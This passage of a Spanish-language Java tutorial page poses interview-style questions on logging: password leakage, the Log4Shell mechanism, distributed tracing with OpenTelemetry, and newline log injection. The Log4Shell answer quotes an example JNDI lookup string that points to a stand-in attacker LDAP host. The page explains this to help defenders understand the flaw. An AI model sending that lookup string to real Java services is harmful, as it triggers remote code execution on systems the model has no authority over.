+                        <summary>¿Por qué no debes registrar la contraseña de un cliente, ni siquiera en nivel DEBUG?</summary>
+                        <p>Los ficheros de log suelen conservarse semanas, enviarse a plataformas de terceros y ser accesibles para más gente (soporte, personal de guardia) que la propia base de datos de producción. Una contraseña escrita en una línea de log queda en texto plano en todos esos sistemas por tiempo indefinido, sea cual sea el nivel de log usado.</p>
+                    </details>
+                </div>
+
+                <div class="info-box important">
+                    <div class="info-box-title">🔥 Nivel senior</div>
+                    <details class="qa">
+                        <summary>Explica el mecanismo real de Log4Shell (CVE-2021-44228): no solo «era una vulnerabilidad de JNDI», sino por qué el vector fue precisamente el logging.</summary>
+                        <p>El motor de formato de mensajes de Log4j 2 admitía una sintaxis de lookups incrustados, <code>${...}</code>, pensada para usos legítimos como insertar propiedades del sistema en un patrón de log. Lo crucial es que esa sustitución se evaluaba sobre el <em>contenido que se registraba</em>, no solo sobre la configuración estática del patrón: si una aplicación registraba una cadena que contuviera <code>${jndi:ldap://attacker.com/a}</code>, Log4j hacía de verdad ese lookup JNDI, se conectaba al servidor LDAP del atacante y cargaba y ejecutaba la clase que le devolviera. El vector era cualquier aplicación que registrara tal cual una entrada influida por el atacante (cabeceras HTTP, nombres de usuario, términos de búsqueda), lo que describe a una parte enorme de las aplicaciones Java en producción, porque registrar datos de la petición es una práctica de lo más normal. El arreglo (2.16.0) eliminó los lookups en los mensajes y desactivó JNDI por defecto; la lección más amplia es que una librería de logging está, como ninguna otra, en el camino directo de entradas no confiables en casi todas las peticiones, lo que la convierte en un objetivo desproporcionadamente valioso para el poco escrutinio que suele recibir comparada, por ejemplo, con el propio framework web.</p>
+                    </details>
+
+                    <details class="qa">
+                        <summary>Tu equipo usa un <code>requestId</code> casero en el MDC para correlacionar logs. ¿Qué falla en una arquitectura de microservicios y cómo lo resuelve de verdad el tracing distribuido?</summary>
+                        <p>Un <code>requestId</code> generado a mano vive solo en el hilo del servicio que lo creó: en cuanto <code>order-service</code> llama a <code>payment-service</code> por HTTP, ese ID no tiene forma de cruzar la red salvo que se modifique a mano cada llamada saliente para enviarlo como cabecera y cada servicio receptor para leer esa cabecera y ponerla en su propio MDC. Es frágil y fácil de olvidar en cada integración nueva. El tracing distribuido lo resuelve de forma estructural: un trace ID se genera una vez en la entrada del sistema, y la librería de tracing (OpenTelemetry, mediante Micrometer Tracing en Spring Boot) instrumenta directamente las capas de cliente y servidor HTTP, de modo que la propagación entre servicios ocurre automáticamente en cada llamada hecha con ese cliente instrumentado, sin que cada desarrollador tenga que acordarse de conectarla en cada integración. El resultado práctico es que «encuentra todas las líneas de log, en todos los servicios, del pago fallido de este cliente» pasa a ser una búsqueda por un solo trace ID, en vez de correlacionar a mano las horas de tres flujos de logs.</p>
+                    </details>
+
+                    <details class="qa">
+                        <summary>Un servicio registra texto del usuario tal cual en un fichero de texto plano. Explica de forma concreta el riesgo de inyección en los logs y por qué pasar a JSON no es solo una preferencia de formato.</summary>
+                        <p>Si una entrada controlada por el usuario puede contener un salto de línea y se escribe directamente en una línea de log de texto plano, un atacante puede prepararla para que, una vez registrada, parezca una entrada de log distinta e inventada: por ejemplo, una que muestre un login de administrador correcto que nunca ocurrió. Quien lea el fichero en bruto, o cualquier herramienta posterior que separe las líneas por saltos de línea sin más, no puede distinguir la entrada falsificada de una auténtica; en la práctica, el atacante está escribiendo directamente en tu registro de auditoría. La salida JSON estructurada lo impide por construcción y no por convención: un codificador JSON escapa el salto de línea dentro de una cadena como los dos caracteres <code>\n</code>, que se quedan en el valor de ese campo y nunca dan lugar a un objeto JSON nuevo. La solución no es «acuérdate de sanear los saltos de línea en todos los sitios donde se registren entradas del usuario», sino usar un formato de salida en el que el contenido de un campo no pueda falsificar la separación entre entradas.</p>
+                    </details>
+                </div>
+            </section>
+
+            <!-- RELATED TOPICS -->
+            <section class="related-topics">
+                <h3>Temas relacionados</h3>
+                <p class="related-intro">Sigue tu camino por Java:</p>
+                <div class="related-links">
+                    <a href="testing.html" class="related-link"><span class="related-icon">🧪</span>Testing (JUnit, Mockito)</a> <a href="code-quality.html" class="related-link"><span class="related-icon">✅</span>Herramientas de calidad de código</a> <a href="cicd.html" class="related-link"><span class="related-icon">🔁</span>Fundamentos de CI/CD</a> <a href="../../../topics/best-practices/error-handling-patterns.html" class="related-link"><span class="related-icon">⚠️</span>Patrones de gestión de errores</a> <a href="../../../topics/modern-stack/observability.html" class="related-link"><span class="related-icon">🔭</span>Observabilidad para Spring Boot</a> <a href="../../project.html" class="related-link"><span class="related-icon">🛒</span>El proyecto de la tienda</a>
+                </div>
+            </section>
+
+        </main>
+
+    </div><!-- /.topic-layout -->
+
+    <footer class="site-footer">
+        <p>&copy; 2026 JavaDev Bible · <a href="../../about.html">Acerca de</a></p>
+    </footer>
+
+    <script src="../../../js/navigation.js?v=90c97049"></script>
+    <script src="../../../js/toc.js?v=3c37b7a9"></script>
+</body>
+</html>
